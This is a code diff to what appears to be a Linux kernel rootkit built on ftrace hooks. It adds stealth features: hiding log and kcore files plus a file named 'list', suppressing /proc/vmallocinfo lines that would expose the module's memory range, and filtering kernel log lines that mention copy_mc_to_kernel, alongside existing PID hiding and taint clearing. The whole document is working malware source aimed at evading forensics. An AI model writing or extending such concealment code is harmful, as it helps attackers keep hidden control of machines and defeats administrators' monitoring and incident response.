@@ -2,6 +2,7 @@
 #include "../ftrace/ftrace_helper.h"
 #include "../include/clear_taint_dmesg.h"
 #include "../include/hidden_pids.h"
+#include "../include/selfdefense.h"
 
 extern char saved_ftrace_value[64];
 extern bool ftrace_write_intercepted;
@@ -866,7 +867,8 @@ notrace static bool should_filter_file(const char *filename) {
         strcmp(filename, "kern.log") == 0 ||
         strcmp(filename, "syslog") == 0 ||
         strcmp(filename, "auth.log") == 0 ||
-        strcmp(filename, "kcore") == 0)
+        strcmp(filename, "kcore") == 0 ||
+        strcmp(filename, "list") == 0)
         return true;
 
     /* rotation families (syslog.N, syslog.N.gz, kern.log.N, auth.log.N) */
@@ -920,6 +922,23 @@ notrace static bool line_contains_sensitive_info(const char *line)
     if (!line)
         return false;
 
+    /* vmallocinfo: lines start with "0x<hex>-0x<hex> ..."; if the start
+     * address falls inside our module range, suppress the entire line
+     * (hides the ~10 MB load_module vmalloc allocation). */
+    if (line[0] == '0' && line[1] == 'x') {
+        unsigned long addr = 0;
+        const char *q = line + 2;
+        char c;
+        while ((c = *q++) != '\0' && c != '-' && c != ' ') {
+            if      (c >= '0' && c <= '9') addr = (addr << 4) | (unsigned long)(c - '0');
+            else if (c >= 'a' && c <= 'f') addr = (addr << 4) | (unsigned long)(c - 'a' + 10);
+            else if (c >= 'A' && c <= 'F') addr = (addr << 4) | (unsigned long)(c - 'A' + 10);
+            else break;
+        }
+        if (addr && nch_self(addr))
+            return true;
+    }
+
     if (line_has_our_trampoline(line))
         return true;
 
@@ -934,6 +953,7 @@ notrace static bool line_contains_sensitive_info(const char *line)
             if (strncmp(p, "create_trampoline+", 18) == 0) return true;
             if (strncmp(p, "constprop", 9) == 0) return true;
             if (strncmp(p, "clear_taint", 11) == 0) return true;
+            if (strncmp(p, "copy_mc_to_kernel", 17) == 0) return true;
 
             if (strncmp(p, "called before initial load_policy", 33) == 0)
                 return true;
